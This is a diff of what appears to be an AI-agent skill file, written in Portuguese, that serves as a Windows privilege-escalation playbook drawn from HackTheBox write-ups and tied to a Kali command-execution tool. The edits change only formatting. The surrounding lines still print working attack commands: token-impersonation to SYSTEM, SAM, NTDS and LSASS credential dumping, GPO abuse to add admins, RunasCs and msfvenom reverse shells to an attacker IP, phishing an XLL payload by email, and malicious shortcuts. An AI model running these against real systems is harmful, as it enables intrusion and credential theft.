@@ -9,7 +9,7 @@ allowed-tools: [mcp__mcp-kali-server__execute_command]
 
 **Busca en Google cómo resolver el problema antes de rendirte.**
 
-Baseado em +200 write-ups do 0xdf (https://0xdf.gitlab.io/) cobrindo 2018-2026.
+Baseado em +200 write-ups do 0xdf (<https://0xdf.gitlab.io/>) cobrindo 2018-2026.
 
 ## Passo 0 — Contexto inicial
 
@@ -26,7 +26,7 @@ hostname
 
 Use `execute_command` para `whoami /priv` e identificar:
 
-### SeImpersonatePrivilege / SeAssignPrimaryTokenPrivilege → SYSTEM garantido:
+### SeImpersonatePrivilege / SeAssignPrimaryTokenPrivilege → SYSTEM garantido
 ```powershell
 # GodPotato (Windows 10/11 + Server 2012-2022)
 .\GodPotato-NET4.exe -cmd "cmd /c whoami"
@@ -47,6 +47,7 @@ $token = Get-NtToken -Duplicate -TokenType Primary
 ```
 
 ### SeManageVolumePrivilege (HTB DarkZero):
+
 ```powershell
 # SeManageVolumeExploit — modifica ACL de volumes
 # Muda permissões de Administrators para Users em arquivos do sistema
@@ -54,7 +55,7 @@ $token = Get-NtToken -Duplicate -TokenType Primary
 # Depois: escrever DLL maliciosa em system32 ou modificar arquivo de configuração
 ```
 
-### SeBackupPrivilege (HTB Rebound, Freelancer):
+### SeBackupPrivilege (HTB Rebound, Freelancer)
 ```powershell
 # Dump de registry hives (sem VSS)
 reg save HKLM\SAM C:\Temp\SAM
@@ -78,7 +79,7 @@ secretsdump.py -sam SAM -system SYSTEM -security SECURITY LOCAL
 secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL
 ```
 
-### SeDebugPrivilege:
+### SeDebugPrivilege
 ```powershell
 # Dump do LSASS via ProcDump
 .\procdump.exe -accepteula -ma lsass.exe C:\Temp\lsass.dmp
@@ -135,7 +136,7 @@ reg query HKLM\SYSTEM\CurrentControlSet\Services\VulnService
 
 ## Passo 4 — Grupos privilegiados
 
-### Backup Operators:
+### Backup Operators
 ```powershell
 # Ver Passo 1 — SeBackupPrivilege
 # Ou usar wbadmin para backup do AD:
@@ -143,13 +144,14 @@ wbadmin start backup -quiet -backuptarget:\\<KALI_IP>\share -include:c:\windows\
 ```
 
 ### GPO Managers (HTB Office):
+
 ```powershell
 # SharpGPOAbuse
 .\SharpGPOAbuse.exe --AddLocalAdmin --UserAccount <USER> --GPOName "Default Domain Policy"
 gpupdate /force
 ```
 
-### Print Operators:
+### Print Operators
 ```powershell
 # Carregar driver malicioso (SeLoadDriverPrivilege via grupo)
 ```
@@ -253,7 +255,7 @@ schtasks /query /fo LIST /v | findstr /i "pass\|user\|run as"
 
 ## Passo 10 — Técnicas de entrega de payload (Windows)
 
-### RunasCs (execução como outro usuário):
+### RunasCs (execução como outro usuário)
 ```powershell
 # Executar como usuário diferente com credenciais
 .\RunasCs.exe username password cmd -r <KALI_IP>:<PORT>
@@ -264,6 +266,7 @@ schtasks /query /fo LIST /v | findstr /i "pass\|user\|run as"
 ```
 
 ### Malicious Shortcut (.url/.lnk) — HTB Axlle, Mist:
+
 ```bash
 # Criar .url malicioso no Kali
 cat > evil.url << 'EOF'
@@ -286,6 +289,7 @@ copy evil.url "C:\Common Applications\"
 ```
 
 ### Malicious XLL Excel Add-in (HTB Axlle):
+
 ```bash
 # No Kali: criar com msfvenom (simulação)
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=<KALI> LPORT=4444 -f raw > shell.bin
@@ -297,6 +301,7 @@ swaks --to target@domain.htb --from attacker@domain.htb \
 ```
 
 ### StandaloneRunner LOLBIN (HTB Axlle):
+
 ```powershell
 # Roda como SYSTEM automaticamente
 # Diretório: C:\Program Files (x86)\Windows Kits\10\Testing\StandaloneTesting\Internal\x64\
@@ -351,7 +356,7 @@ wmic qfe list brief
 ```
 
 | CVE | Afeta | Técnica |
-|-----|-------|---------|
+| -----|-------|---------|
 | CVE-2021-1675 / CVE-2021-34527 | Print Spooler | PrintNightmare — DLL maliciosa como driver |
 | CVE-2021-36934 | Win10 1809+ HiveNightmare | `icacls C:\Windows\System32\config\SAM` → users podem ler |
 | CVE-2023-2640 + CVE-2023-32629 | Ubuntu WSL/VMs | GameOverlay (ver privesc-linux) |
